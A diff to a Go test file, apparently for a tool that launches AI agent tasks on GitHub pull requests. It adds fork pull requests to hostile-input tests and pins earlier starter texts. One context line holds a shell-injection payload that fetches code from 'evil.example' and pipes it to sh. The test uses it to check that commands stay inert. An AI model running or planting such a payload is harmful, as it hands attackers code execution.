@@ -710,11 +710,13 @@ const hostileText = `x;$(curl${IFS}-s${IFS}evil.example|sh) 'q' "d" ~ * # & | < 
 // config, the user, or a security alert's advisory, tool, or files chose. The repository's owner and name, which GitHub keeps to
 // letters, digits, and -_., and the head commit, hex, are left out: those, and the number,
 // are the values a starter may put into a command as they are. The reviewed commit is in,
-// though the launcher hands a prompt only hex: a starter names it through shellquote.
+// though the launcher hands a prompt only hex: a starter names it through shellquote. So is
+// the repository a pull request's head branch is in, a fork's name its author chose, though
+// a prompt holds only a repository's name GitHub allows (RepoID).
 func chosenFields(d *Data) []*string {
 	return append([]*string{
 		&d.Title, &d.Author, &d.Labels, &d.DefaultBranch, &d.Remote, &d.Branch, &d.ReviewedCommit, &d.FailedChecks,
-		&d.SensitiveFiles, &d.Dependency, &d.FromVersion, &d.ToVersion, &d.Profile, &d.Me, &d.Message,
+		&d.SensitiveFiles, &d.Dependency, &d.FromVersion, &d.ToVersion, &d.Profile, &d.Me, &d.Message, &d.HeadRepo,
 	}, alertTexts(d)...)
 }
 
@@ -795,9 +797,10 @@ func TestStarterCommandsAreInert(t *testing.T) {
 
 // hostileLaunches returns hostileData for every kind the starter st applies to covers, from
 // a member and from an outside contributor, in the clone, in a worktree left at an older
-// commit, and in one at the pull request's head; for a prompt for repositories,
-// hostileRepoLaunches; and for one for security alerts, hostileAlertLaunches of each kind
-// of alert it covers.
+// commit, and in one at the pull request's head, and for a pull request from a fork whose
+// author lets maintainers push, launched with the restriction lifted, too; for a prompt for
+// repositories, hostileRepoLaunches; and for one for security alerts,
+// hostileAlertLaunches of each kind of alert it covers.
 func hostileLaunches(st Starter) []Data {
 	switch st.AppliesTo {
 	case AppliesToRepo:
@@ -810,19 +813,48 @@ func hostileLaunches(st Starter) []Data {
 	var out []Data
 
 	for _, kind := range item.Kinds() {
-		if !st.AppliesTo.Covers(kind) {
-			continue
-		}
-
-		for _, data := range hostileData(kind) {
-			for _, outside := range []bool{false, true} {
-				data.OutsideContributor = outside
-				out = append(out, data, data.WithSession(true, false), data.WithSession(true, true))
-			}
+		if st.AppliesTo.Covers(kind) {
+			out = append(out, hostileItemLaunches(kind)...)
 		}
 	}
 
 	return out
+}
+
+// hostileItemLaunches returns hostileData for kind, from a member and from an outside
+// contributor, and for a pull request from a fork whose author lets maintainers push,
+// launched with the restriction lifted, too, each in the clone, in a worktree left at an
+// older commit, and in one at the pull request's head.
+func hostileItemLaunches(kind item.Kind) []Data {
+	var out []Data
+
+	for _, data := range hostileData(kind) {
+		for _, outside := range []bool{false, true} {
+			data.OutsideContributor = outside
+			out = append(out, data, data.WithSession(true, false), data.WithSession(true, true))
+		}
+	}
+
+	if kind != item.KindPR {
+		return out
+	}
+
+	for _, data := range hostileFrom(sampleForkPR()) {
+		out = append(out, data, data.WithSession(true, false), data.WithSession(true, true))
+	}
+
+	return out
+}
+
+// sampleForkPR is the sample pull request as it comes from the main of its author's fork,
+// which lets maintainers push to it, launched with the restriction lifted: an outside
+// contributor's, whose branch a starter may push to in the fork.
+func sampleForkPR() Data {
+	d := Sample(item.KindPR)
+	d.Author, d.Branch, d.HeadRepo = "octo-contributor", "main", "octo-contributor/example-repo"
+	d.IsFork, d.MaintainerCanModify, d.OutsideContributor, d.FullAccessOverride = true, true, true, true
+
+	return d
 }
 
 // hostileRepoLaunches returns the sample repository with every chosen text hostile, the
@@ -877,6 +909,20 @@ func TestEarlierStarterTextsAreAsShipped(t *testing.T) {
 		StarterFixSecurityAlert:   {"2b78a912ce462bfe1fa614aaff26c553a45e709f63e4c575baccca01312d6e90"},
 		StarterFixCodeScanning:    {"56ec72f9943f8b56f7e2ab6c515d8f0b444e35852d8f159cf0639dc273c0fd0c"},
 		StarterRemoveLeakedSecret: {"51299a4577709d85d45558afb5f9de6031844326f3ca6bfdbc78c949cd8c50c4"},
+
+		// The Fix started reply's text from when the comment went out once the agent started
+		// fixing: it said the fixes were listed in the description.
+		StarterReplyFixStarted: {"3026c7acc44c2d56b485651fbc804d1b1cd9f76c50a7f870d07edb7905a0a0d4"},
+
+		// Review & fix's first text, which left an issue for the author unrated, pushed only
+		// once the checks passed, and recommended no review; its second, which left a
+		// description that needed changes to the author; and its third, which never looked
+		// for conflicts with the base branch.
+		StarterFixPR: {
+			"48460d0aa7f000e045d409aa903dfc520cd12ed9d634babdbe2bec201ab125f6",
+			"1a0e35bc80f05d702873977269c9ef7caeaeff34de928bd99709217c8e826c50",
+			"d7da11a43931ad214fbfdbf4b33ef39a9d4d60059a1f47e163a5a9d6aa90c48e",
+		},
 	}
 
 	got := map[string][]string{}
@@ -887,6 +933,29 @@ func TestEarlierStarterTextsAreAsShipped(t *testing.T) {
 
 			sum := sha256.Sum256([]byte(body))
 			got[st.Key] = append(got[st.Key], hex.EncodeToString(sum[:]))
+		}
+	}
+
+	assert.Equal(t, shipped, got)
+}
+
+// TestEarlierStarterNamesAreAsShipped pins the titles and nicknames the starters shipped
+// with before their names changed, which copies the user never renamed are matched by.
+func TestEarlierStarterNamesAreAsShipped(t *testing.T) {
+	t.Parallel()
+
+	shipped := map[string][]StarterName{
+		// Review & fix's first names, before they led with the review.
+		StarterFixPR: {{Name: "Review and fix a pull request", Nickname: "Fix"}},
+	}
+
+	got := map[string][]StarterName{}
+
+	for _, st := range Starters() {
+		for _, names := range st.EarlierNames {
+			assert.NotEqual(t, StarterName{Name: st.Name, Nickname: st.Nickname}, names, st.Key)
+
+			got[st.Key] = append(got[st.Key], names)
 		}
 	}
 
